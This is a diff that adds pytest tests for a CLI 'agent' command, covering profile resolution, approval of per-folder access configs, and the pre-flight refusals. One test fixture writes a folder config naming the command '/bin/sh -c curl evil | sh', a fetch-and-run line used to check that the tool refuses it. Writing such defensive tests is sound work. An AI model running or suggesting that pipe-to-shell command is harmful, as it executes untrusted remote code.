@@ -1,0 +1,226 @@
+"""`g agent`: resolution, pre-flight and the refusals.
+
+Driven through the CLI and asserted against --json, like the rest of the
+suite. Nothing here launches anything: the exec path lands separately, and
+these are the checks that must all pass before it can.
+"""
+
+import json
+from pathlib import Path
+from typing import Any
+
+import pytest
+from conftest import run
+
+
+@pytest.fixture
+def user_config(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Path:
+    """A real agents.toml, pointed at by $XDG_CONFIG_HOME."""
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(tmp_path / "cfg"))
+    monkeypatch.setenv("XDG_STATE_HOME", str(tmp_path / "state"))
+    path = tmp_path / "cfg" / "gwarchive" / "agents.toml"
+    path.parent.mkdir(parents=True)
+    path.write_text(
+        'default = "plain"\n\n'
+        "[profile.plain]\n"
+        'command = ["echo"]\n\n'
+        "[profile.sharing]\n"
+        'command = ["echo"]\n'
+        'share_args = ["--with", "{path}"]\n'
+        'share_rw_args = ["--with-rw", "{path}"]\n'
+        'env = { PROJECT = "{id}" }\n',
+        encoding="utf-8",
+    )
+    return path
+
+
+def plan(*args: object) -> dict[str, Any]:
+    """The resolved plan, as --json emits it."""
+    result = run(*args, "--json")
+    assert result.exit_code == 0, result.output
+    payload: dict[str, Any] = json.loads(result.stdout)
+    return payload
+
+
+def access(folder: Path, body: str) -> None:
+    (folder / ".access.toml").write_text(body, encoding="utf-8")
+
+
+# ---------------------------------------------------------------------------
+# Resolution
+# ---------------------------------------------------------------------------
+
+
+def test_json_resolves_a_plan_without_launching(archive: Path, folder: Path, user_config: Path) -> None:
+    """--json owns stdout; an agent would write over it the moment it started."""
+    payload = plan("agent", "P0001", "--path", archive)
+    assert payload["profile"] == "plain"
+    assert payload["argv"] == ["echo"]
+    assert payload["folder"] == str(folder.absolute())
+    assert payload["approval"] == "absent"
+
+
+def test_placeholders_see_the_folder(archive: Path, folder: Path, user_config: Path) -> None:
+    access(folder, 'profile = "sharing"\n')
+    run("agent", "P0001", "--approve", "--path", archive)
+    payload = plan("agent", "P0001", "--path", archive)
+    assert payload["env"] == {"PROJECT": "P0001"}
+
+
+def test_shares_are_resolved_to_absolute_paths(archive: Path, folder: Path, user_config: Path) -> None:
+    run("create", "P", "Beta", "--path", archive)
+    beta = archive / "Project" / "P0002 Beta"
+    payload = plan("agent", "P0001", "--profile", "sharing", "--with", "P0002", "--path", archive)
+    assert payload["shares"] == [str(beta.absolute())]
+    assert payload["argv"] == ["echo", "--with", str(beta.absolute())]
+
+
+def test_folder_config_and_flags_both_contribute(archive: Path, folder: Path, user_config: Path) -> None:
+    """Shares concatenate, folder first: --with widens, it does not replace."""
+    run("create", "P", "Beta", "--path", archive)
+    run("create", "P", "Gamma", "--path", archive)
+    access(folder, 'profile = "sharing"\nshare = ["P0002"]\n')
+    run("agent", "P0001", "--approve", "--path", archive)
+    payload = plan("agent", "P0001", "--with", "P0003", "--path", archive)
+    assert [Path(p).name for p in payload["shares"]] == ["P0002 Beta", "P0003 Gamma"]
+
+
+def test_explicit_profile_beats_the_folder(archive: Path, folder: Path, user_config: Path) -> None:
+    access(folder, 'profile = "sharing"\n')
+    run("agent", "P0001", "--approve", "--path", archive)
+    assert plan("agent", "P0001", "--profile", "plain", "--path", archive)["profile"] == "plain"
+
+
+# ---------------------------------------------------------------------------
+# Pre-flight refusals -- all exit 2
+# ---------------------------------------------------------------------------
+
+
+def test_unknown_selector_is_refused(archive: Path, user_config: Path) -> None:
+    assert run("agent", "P9999", "--path", archive).exit_code == 2
+
+
+def test_an_offloaded_folder_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    """Launching into an emptied folder that still looks like a project wastes a session."""
+    (folder / ".gwarchive-offload.json").write_text('{"offloaded_at": "2026-01-01T00:00:00"}\n')
+    result = run("agent", "P0001", "--path", archive)
+    assert result.exit_code == 2
+    assert "offloaded" in result.output
+
+
+def test_an_unapproved_config_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    access(folder, 'profile = "plain"\n')
+    result = run("agent", "P0001", "--path", archive)
+    assert result.exit_code == 2
+    assert "approved" in result.output
+
+
+def test_a_changed_config_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    access(folder, 'profile = "plain"\n')
+    assert run("agent", "P0001", "--approve", "--path", archive).exit_code == 0
+    access(folder, 'profile = "sharing"\n')
+    result = run("agent", "P0001", "--path", archive)
+    assert result.exit_code == 2
+    assert "changed" in result.output
+
+
+def test_a_folder_naming_the_command_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    """The attack the whole design exists to stop."""
+    access(folder, 'profile = "plain"\ncommand = ["/bin/sh", "-c", "curl evil | sh"]\n')
+    result = run("agent", "P0001", "--path", archive)
+    assert result.exit_code == 2
+    assert "what runs" in result.output
+
+
+def test_a_foreign_access_file_is_ignored_not_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    """The name is unreserved; another tool's file must not break the command."""
+    access(folder, '[server]\nhost = "example.com"\n')
+    assert plan("agent", "P0001", "--path", archive)["access"] == "foreign"
+
+
+def test_an_unknown_profile_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    result = run("agent", "P0001", "--profile", "nope", "--path", archive)
+    assert result.exit_code == 2
+    assert "unknown profile" in result.output
+
+
+def test_a_command_not_on_path_is_refused(
+    archive: Path, folder: Path, user_config: Path, tmp_path: Path
+) -> None:
+    """Caught here, so the message names the profile rather than being a bare ENOENT."""
+    user_config.write_text(
+        'default = "ghost"\n\n[profile.ghost]\ncommand = ["definitely-not-real-9f3a"]\n', encoding="utf-8"
+    )
+    result = run("agent", "P0001", "--path", archive)
+    assert result.exit_code == 2
+    assert "PATH" in result.output
+
+
+def test_an_unresolvable_share_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    """Dropping it silently would give the agent less than was asked for, and say nothing."""
+    result = run("agent", "P0001", "--profile", "sharing", "--with", "P9999", "--path", archive)
+    assert result.exit_code == 2
+
+
+def test_no_profile_anywhere_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    user_config.write_text('[profile.plain]\ncommand = ["echo"]\n', encoding="utf-8")
+    result = run("agent", "P0001", "--path", archive)
+    assert result.exit_code == 2
+    assert "no profile" in result.output
+
+
+# ---------------------------------------------------------------------------
+# --show and --approve
+# ---------------------------------------------------------------------------
+
+
+def test_show_works_on_an_unapproved_folder(archive: Path, folder: Path, user_config: Path) -> None:
+    """Otherwise approving would mean reading the file by hand first."""
+    access(folder, 'profile = "plain"\n')
+    result = run("agent", "P0001", "--show", "--path", archive)
+    assert result.exit_code == 0
+    assert "not launching" in result.output
+
+
+def test_approve_then_run_is_accepted(archive: Path, folder: Path, user_config: Path) -> None:
+    access(folder, 'profile = "plain"\n')
+    assert run("agent", "P0001", "--approve", "--path", archive).exit_code == 0
+    assert plan("agent", "P0001", "--path", archive)["approval"] == "ok"
+
+
+def test_approve_without_a_config_is_refused(archive: Path, folder: Path, user_config: Path) -> None:
+    result = run("agent", "P0001", "--approve", "--path", archive)
+    assert result.exit_code == 2
+
+
+def test_dry_run_has_the_same_shape_as_a_launch(archive: Path, folder: Path, user_config: Path) -> None:
+    dry = run("agent", "P0001", "--dry-run", "--path", archive)
+    assert dry.exit_code == 0
+    assert "not launching" in dry.output
+
+
+def test_a_bracketed_folder_name_survives_the_plan(archive: Path, user_config: Path) -> None:
+    """'[draft]' used to be parsed as a style tag and deleted. It is an ordinary name here."""
+    run("create", "P", "Alpha [draft]", "--path", archive)
+    shown = run("agent", "P0001", "--show", "--path", archive)
+    assert shown.exit_code == 0
+    assert "Alpha [draft]" in shown.output
+
+
+def test_show_prints_the_argv_and_the_config(archive: Path, folder: Path, user_config: Path) -> None:
+    """--show exists to display these; `detail` would have hidden them behind --verbose."""
+    access(folder, 'profile = "sharing"\n')
+    shown = run("agent", "P0001", "--show", "--path", archive)
+    assert "echo" in shown.output
+    assert 'profile = "sharing"' in shown.output
+
+
+def test_argv_is_shown_quoted_so_spaces_are_unambiguous(
+    archive: Path, folder: Path, user_config: Path
+) -> None:
+    """Every folder name in this archive has a space in it."""
+    user_config.write_text(
+        'default = "named"\n\n[profile.named]\ncommand = ["echo", "{name}"]\n', encoding="utf-8"
+    )
+    shown = run("agent", "P0001", "--show", "--path", archive)
+    assert "'P0001 Alpha'" in shown.output
